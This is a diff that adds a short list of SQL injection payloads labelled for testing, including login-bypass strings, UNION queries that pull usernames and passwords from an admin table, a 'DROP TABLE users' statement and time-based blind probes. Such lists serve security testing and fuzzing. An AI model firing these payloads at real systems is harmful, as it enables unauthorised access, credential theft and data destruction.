@@ -1,0 +1,11 @@
+# SQL Injection Payloads for Testing
+' OR '1'='1
+' OR 1=1 --
+1 UNION SELECT NULL,NULL,NULL
+1; DROP TABLE users;--
+admin' OR 1=1#
+' OR 'x'='x
+1' AND SLEEP(5)--
+1' AND BENCHMARK(10000000, MD5('a'))--
+' OR (1=1)--
+' UNION SELECT username, password FROM admin--
